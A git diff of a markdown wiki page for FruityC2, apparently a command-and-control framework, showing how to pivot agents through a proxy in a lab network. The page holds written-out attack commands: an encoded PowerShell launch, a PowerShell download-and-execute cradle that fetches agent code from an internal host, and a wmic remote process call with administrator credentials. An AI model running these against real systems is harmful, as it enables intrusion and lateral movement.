@@ -28,6 +28,7 @@ To deploy the Proxy, I’m using shell_job command from the current agent, using
 Note: In this example the Proxy is executed in the same machine being used as an exit node, but this is not required, you can deploy the Proxy on any machine. 
 
 Command example:
+<br>
 `shell_job cmd /C powershell -e JABkAG…`
 
 <img src="http://i.imgur.com/pJbbbuu.png" w-idth="760">
@@ -38,14 +39,16 @@ To push the agent-code we need to run:
 push_agent proxy_machine proxy_port
 
 Command example:
-push_agent localhost 8080
+<br>
+`push_agent localhost 8080`
 
 <img src="http://i.imgur.com/1TnXbUm.png" w-idth="760">
 
 So now we can get the agent-code directly from the Proxy. We have different options to do this, but for this example I use the following command:
 
 Command example:
-IEX ((new-object net.webclient).downloadstring('http://172.16.45.149:8080/get_agent'))
+<br>
+`IEX ((new-object net.webclient).downloadstring('http://172.16.45.149:8080/get_agent'))`
 
 As part of FruityC2 interface, we have now a powershell encoder that can be used to encode the above code.
 
@@ -61,41 +64,46 @@ shell wmic /node:172.16.45.175 /user:administrator /password:x.123456 process ca
 After executing the above command, a new agent is deployed on the server and this agent is already connected to the proxy, but we need to link (sync) the exit node with the proxy to get the updated list of agents passing through the Proxy. We need to take this action every time that a new agent is connected to the Proxy.
 
 Command example:
-proxy_link localhost 8080
+<br>
+`proxy_link localhost 8080`
 
 <img src="http://i.imgur.com/mABkJaB.png" w-idth="760">
 
 As result of the proxy_link command, we can see a new machine in the list that has a different icon (link). This means that the machine is not connected directly to FruityC2, and is routed through another agent. 
 
-FruityC2<=>172.16.45.149<=>proxy<=>172.16.45.175
+`FruityC2<=>172.16.45.149<=>proxy<=>172.16.45.175`
 
 <img src="http://i.imgur.com/vLyS4cy.png" w-idth="760">
 
 We can execute any command on the linked nodes. The command is sent from the exit node to the Proxy, and is taken by the destination agent from the Proxy. The Proxy is passive waiting for agent’s actions.
 
 Command example:
-shell whoami
+<br>
+`shell whoami`
 
 <img src="http://i.imgur.com/j25nGB5.png" w-idth="760">
 
 I'm going to compromise another machine (WSTATION-C). On this example, I executed the command manually, to request and execute the agent-code from the proxy.
 
 Command example:
-powershell -c "IEX ((new-object net.webclient).downloadstring('http://172.16.45.149:8080/get_agent'))"
+<br>
+`powershell -c "IEX ((new-object net.webclient).downloadstring('http://172.16.45.149:8080/get_agent'))"`
 
 <img src="http://i.imgur.com/gUfASjE.png" w-idth="760">
 
 Now we need link the new agent with the exit node. To do this we just need to execute proxy_link.
 
 Command example:
-proxy_link localhost 8080
+<br>
+`proxy_link localhost 8080`
 
 <img src="http://i.imgur.com/nqG4PSg.png" w-idth="760">
 
 We can see that now we have 2 agents connected to the Proxy
 
-FruityC2<=>172.16.45.149<=>proxy<=>172.16.45.175
-FruityC2<=>172.16.45.149<=>proxy<=>172.16.45.137
+`FruityC2<=>172.16.45.149<=>proxy<=>172.16.45.175`
+<br>
+`FruityC2<=>172.16.45.149<=>proxy<=>172.16.45.137`
 
 Note: There is no limit of agents that we can connect to the Proxy ;)
 
